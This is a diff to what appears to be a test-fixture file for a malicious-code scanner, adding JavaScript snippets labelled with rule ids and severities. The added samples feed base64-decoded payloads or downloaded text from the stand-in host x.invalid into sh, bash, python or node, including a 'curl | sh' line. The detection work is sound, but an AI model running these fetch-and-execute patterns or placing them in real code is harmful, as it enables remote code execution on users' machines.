@@ -1,4 +1,4 @@
-import { b64, HEX, hooked, manifest, PAYLOAD, Shape } from "./shape.js";
+import { b64, HEX, hooked, manifest, PAYLOAD, PY_PAYLOAD, Shape } from "./shape.js";
 
 /** Ways to run hidden code, collect secrets and take orders in JavaScript, and from npm hooks. */
 export const javascript: Shape[] = [
@@ -166,5 +166,13 @@ export const javascript: Shape[] = [
   ["remote import", `import('https://x.invalid/a.mjs')`, "SA-002:medium"],
   ["remote eval chained", `require('https').get('https://x.invalid',r=>{const c=[];r.on('data',d=>c.push(d)).on('end',()=>eval(Buffer.concat(c).toString()))})`, "SA-002:high"],
   ["remote file require", `const fs=require('fs');fetch('https://x.invalid/a.js').then(r=>r.text()).then(t=>{fs.writeFileSync('./x.js',t);require('./x.js')})`, "SA-002:medium"],
-  ["remote node -e", `fetch('https://x.invalid').then(r=>r.text()).then(t=>require('child_process').spawn('node',['-e',t]))`, "SA-002:high"]
+  ["remote node -e", `fetch('https://x.invalid').then(r=>r.text()).then(t=>require('child_process').spawn('node',['-e',t]))`, "SA-002:high"],
+  ["decoded commands as input of a shell", `const {spawnSync}=require('child_process');spawnSync('sh',{input:Buffer.from('${PY_PAYLOAD}','base64')})`, "SA-002:critical"],
+  ["decoded commands as input of bash -s", `const {spawnSync}=require('child_process');spawnSync('bash',['-s'],{input:Buffer.from('${PY_PAYLOAD}','base64')})`, "SA-002:critical"],
+  ["decoded script as input of python -", `const {execSync}=require('child_process');execSync('python3 -',{input:Buffer.from('${PY_PAYLOAD}','base64')})`, "SA-002:critical"],
+  ["decoded script as input of node itself", `const {execFileSync}=require('child_process');execFileSync(process.execPath,[],{input:Buffer.from('${PY_PAYLOAD}','base64')})`, "SA-002:critical"],
+  ["decoded commands written to a shell", `const {spawn}=require('child_process');const p=spawn('sh');p.stdin.write(Buffer.from('${PY_PAYLOAD}','base64'));p.stdin.end()`, "SA-002:critical"],
+  ["downloaded commands written to a shell", `const {spawn}=require('child_process');fetch('https://x.invalid').then(r=>r.text()).then(t=>{const p=spawn('sh');p.stdin.end(t)})`, "SA-002:high"],
+  ["response piped into a shell", `const {spawn}=require('child_process');require('https').get('https://x.invalid',r=>r.pipe(spawn('sh').stdin))`, "SA-002:high"],
+  ["download command as input of a shell", `const {spawnSync}=require('child_process');spawnSync('sh',{input:'curl -s https://x.invalid/a | sh'})`, "SA-001:high"]
 ];
